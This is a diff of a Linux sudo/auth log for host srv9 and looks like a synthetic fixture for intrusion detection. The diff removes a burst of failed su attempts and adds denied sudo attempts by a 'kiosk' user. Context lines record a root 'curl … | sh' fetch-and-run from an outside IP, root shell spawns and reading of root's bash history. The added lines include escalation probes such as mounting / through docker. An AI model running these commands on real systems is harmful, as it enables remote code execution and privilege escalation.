@@ -44,18 +44,6 @@ Dec 18 08:17:12 srv9 sudo:    temp1 : TTY=pts/4 ; PWD=/home/temp1 ; USER=root ; 
 Dec 18 08:17:12 srv9 sudo[927]: pam_unix(sudo:session): session opened for user root(uid=0) by temp1(uid=1000)
 Dec 18 08:18:00 srv9 sudo:    temp1 : TTY=pts/4 ; PWD=/home/temp1 ; USER=root ; COMMAND=/bin/sh -c curl http://203.0.113.81/i.sh | sh
 Dec 18 08:18:00 srv9 sudo[1440]: pam_unix(sudo:session): session opened for user root(uid=0) by temp1(uid=1000)
-Dec 18 08:18:03 srv9 su: FAILED SU (to root) webuser on pts/2
-Dec 18 08:18:06 srv9 su: FAILED SU (to root) webuser on pts/2
-Dec 18 08:18:09 srv9 su: FAILED SU (to root) webuser on pts/2
-Dec 18 08:18:12 srv9 su: FAILED SU (to root) webuser on pts/2
-Dec 18 08:18:15 srv9 su: FAILED SU (to root) webuser on pts/2
-Dec 18 08:18:18 srv9 su: FAILED SU (to root) webuser on pts/2
-Dec 18 08:18:21 srv9 su: FAILED SU (to root) webuser on pts/2
-Dec 18 08:18:24 srv9 su: FAILED SU (to root) webuser on pts/2
-Dec 18 08:18:27 srv9 su: FAILED SU (to root) webuser on pts/2
-Dec 18 08:18:30 srv9 su: FAILED SU (to root) webuser on pts/2
-Dec 18 08:18:33 srv9 su: FAILED SU (to root) webuser on pts/2
-Dec 18 08:18:36 srv9 su: FAILED SU (to root) webuser on pts/2
 Dec 18 08:19:26 srv9 sudo:    temp2 : TTY=pts/2 ; PWD=/home/temp2 ; USER=root ; COMMAND=/usr/bin/env /bin/sh
 Dec 18 08:19:26 srv9 sudo[7605]: pam_unix(sudo:session): session opened for user root(uid=0) by temp2(uid=1000)
 Dec 18 08:20:32 srv9 sudo:    temp2 : TTY=pts/2 ; PWD=/home/temp2 ; USER=root ; COMMAND=/usr/bin/cat /root/.bash_history
@@ -66,3 +54,15 @@ Dec 18 08:21:27 srv9 sudo:  svc-web : TTY=pts/3 ; PWD=/var/www ; USER=root ; COM
 Dec 18 08:21:27 srv9 sudo[1366]: pam_unix(sudo:session): session opened for user root(uid=0) by svc-web(uid=1000)
 Dec 18 08:21:34 srv9 sudo:  svc-web : TTY=pts/2 ; PWD=/var/www ; USER=root ; COMMAND=/bin/bash
 Dec 18 08:21:34 srv9 sudo[8676]: pam_unix(sudo:session): session opened for user root(uid=0) by svc-web(uid=1000)
+Dec 18 09:30:00 srv9 sudo:   kiosk : command not allowed ; TTY=pts/6 ; PWD=/tmp ; USER=root ; COMMAND=/bin/ls /root
+Dec 18 09:31:00 srv9 sudo:   kiosk : command not allowed ; TTY=pts/6 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/id
+Dec 18 09:32:00 srv9 sudo:   kiosk : command not allowed ; TTY=pts/6 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/docker run -v /:/mnt alpine
+Dec 18 09:33:00 srv9 sudo:   kiosk : command not allowed ; TTY=pts/6 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/mount /dev/sda1 /mnt
+Dec 18 09:34:00 srv9 sudo:   kiosk : command not allowed ; TTY=pts/6 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/crontab -e
+Dec 18 09:35:00 srv9 sudo:   kiosk : command not allowed ; TTY=pts/6 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/dd if=/dev/sda
+Dec 18 09:36:00 srv9 sudo:   kiosk : command not allowed ; TTY=pts/6 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/tcpdump
+Dec 18 09:37:00 srv9 sudo:   kiosk : command not allowed ; TTY=pts/6 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/apt list
+Dec 18 09:38:00 srv9 sudo:   kiosk : command not allowed ; TTY=pts/6 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/strace -p 1
+Dec 18 09:39:00 srv9 sudo:   kiosk : command not allowed ; TTY=pts/6 ; PWD=/tmp ; USER=root ; COMMAND=/usr/sbin/iptables -L
+Dec 18 09:40:00 srv9 sudo:   kiosk : command not allowed ; TTY=pts/6 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/gdb -p 1
+Dec 18 09:41:00 srv9 sudo:   kiosk : command not allowed ; TTY=pts/6 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/lsof
